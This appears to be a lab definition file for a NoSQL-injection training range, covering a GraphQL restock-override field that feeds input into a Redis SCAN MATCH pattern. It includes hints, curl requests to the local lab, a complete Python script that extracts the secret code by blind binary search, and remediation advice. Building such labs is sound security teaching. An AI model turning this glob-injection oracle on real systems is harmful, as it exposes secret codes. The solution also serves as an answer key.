@@ -1,0 +1,130 @@
+# GQL-VH-03: Classes only. Lab data for the NoSQLi Range academy.
+id: GQL-VH-03
+order: 66
+title: Classes only
+category: graphql-api
+technique: engine
+api: graphql
+api_entry: http://127.0.0.1:8680/graphql/stores (introspection off)
+difficulty: Very Hard
+engine: redis
+engine_version: Redis 8.2.11
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-155
+  - CWE-204
+summary: The store tablets' GraphQL API has introspection off but suggests field names. restockOverride places the code in a SCAN MATCH
+  pattern after removing * and ? and upper-casing it; [..] classes keep their meaning, so a code made of classes is a true/false question.
+scenario: Store managers allow a restock above the weekly limit with their store's 6-character override code on the store tablets (POST
+  /graphql/stores, Developers page). Harbourfront (S-03) is about to receive a large restock.
+objective: Confirm Harbourfront's (S-03) restock override code.
+application:
+  feature: 'Store tablets GraphQL API: restockOverride (Redis)'
+  route: POST /graphql/stores (restockOverride)
+  vulnerable_parameter: code
+  other_parameters:
+  - store
+  query_context: SCAN … MATCH <ns>:restock:<store>:<code> after * and ? are removed and the code is upper-cased
+  start: /developers
+query:
+  vulnerable: SCAN 0 MATCH nm2:gqlvh03:restock:S-03:[2-H][2-Z][2-Z][2-Z][2-Z][2-Z] COUNT 500
+  secure: 'EXISTS nm2:gqlvh03:restock:S-03:AB23CD   // the code: six letters or digits'
+learning_objectives:
+- Map a schema without introspection from validation suggestions.
+- Recognise a Redis glob behind a GraphQL field.
+- Build full-length class patterns when the single-character wildcard is filtered.
+prerequisites:
+- GQL-08 and RED-02 help.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: (none)
+  password: (none)
+  role: 'Any visitor: no account is needed'
+completion:
+  rule: target_documents_returned
+  condition: restockOverride confirmed Harbourfront's exact override code.
+  evidence: The shop reports the override an exact code confirmed; the validator compares it with Harbourfront's override.
+reset:
+  procedure: Rebuilds nm2_lab_gqlvh03 and deletes and reseeds this lab's Redis namespace with new ACL passwords with new override codes.
+    Your progress is kept.
+  scope:
+  - mongodb
+  - redis
+secure_implementation:
+  reference: services/shop/src/features/graphql-hub.js (region NM2:GQL-VH-03 secure, restockOverride)
+  summary: The code must be six letters or digits, and the key is read by its exact name (EXISTS), never by a pattern.
+code:
+  region: NM2:GQL-VH-03
+  vulnerable: services/shop/src/vulnerable/gqlvh03-restock-classes.js
+  secure: services/shop/src/features/graphql-hub.js
+source_to_sink:
+- 'Source: code of restockOverride on POST /graphql/stores.'
+- 'Filter: * and ? removed, upper-cased, 64 characters at most.'
+- 'Sink: SCAN … MATCH <ns>:restock:<store>:<code>.'
+- 'Observed: true or false; the exact code is confirmed.'
+root_cause: 'Input placed in a Redis glob with an incomplete filter: [..] classes survive and still match one character each.'
+remediation:
+- Look up one exact key (EXISTS); never build SCAN or KEYS patterns from input.
+- Check the code's format before it is used.
+- Turn off field suggestions along with introspection when a schema is private.
+hints:
+- Introspection is off, but a misspelt field gets a suggestion.
+- '* and ? are removed. What other glob syntax matches exactly one character?'
+- '[2-Z][2-Z][2-Z][2-Z][2-Z][2-Z] is true for any six-character code. Narrow the first class.'
+solution:
+  walkthrough:
+  - text: 'Copy the Cookie header of any NexaMart2 request in the browser where you launched the lab into $C (it binds your requests
+      to this lab instance). Introspection is off, but validation suggests names:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' -d '{"query": "{ restock }"}' http://127.0.0.1:8680/graphql/stores
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' -d '{"query": "{ restockOverride }"}' http://127.0.0.1:8680/graphql/stores
+  - text: 'A code made of six classes matches any code; one narrowed class asks about one character:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' -d '{"query": "{ restockOverride(store: \"S-03\", code: \"[2-Z][2-Z][2-Z][2-Z][2-Z][2-Z]\") }"}' http://127.0.0.1:8680/graphql/stores
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' -d '{"query": "{ restockOverride(store: \"S-03\", code: \"[2-H][2-Z][2-Z][2-Z][2-Z][2-Z]\") }"}' http://127.0.0.1:8680/graphql/stores
+  - text: 'Settle each character with five questions, then send the code itself: restockOverride confirms it and the lab is solved;
+      in the secure build a class is never true. The complete solution script:'
+    code: |-
+      # GQL-VH-03 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")  # the code alphabet (no I, O, 0 or 1)
+
+
+      def gql(query, variables=None, path="/graphql/hub"):
+          return s.post(SHOP + path, json={"query": query, "variables": variables or {}}).json()
+
+      STORE = "S-03"  # Harbourfront
+      ANY = "[2-Z]"  # * and ? are removed; a class still matches one character
+
+
+      def cls(cands):
+          return f"[{cands[0]}-{cands[-1]}]" if len(cands) > 1 else cands[0]
+
+
+      def ok(pattern):
+          d = gql("query($s: String!, $c: String!) { restockOverride(store: $s, code: $c) }", {"s": STORE, "c": pattern}, path="/graphql/stores")
+          return (d.get("data") or {}).get("restockOverride") is True
+
+
+      if not ok(ANY * 6):
+          sys.exit("no oracle: the code is not matched as a pattern")
+      code = ""
+      for pos in range(6):
+          cands = A
+          while len(cands) > 1:
+              half = cands[: len(cands) // 2]
+              cands = half if ok(code + cls(half) + ANY * (5 - pos)) else cands[len(cands) // 2:]
+          code += cands[0]
+      print(code, ok(code))
+database_notes: In SCAN … MATCH, [2-H] matches one character between 2 and H in byte order. Removing * and ? leaves classes, ranges
+  and escapes in place.
+regression_test: tests/e2e/test_labs.py::test_exploit[GQL-VH-03-vulnerable]
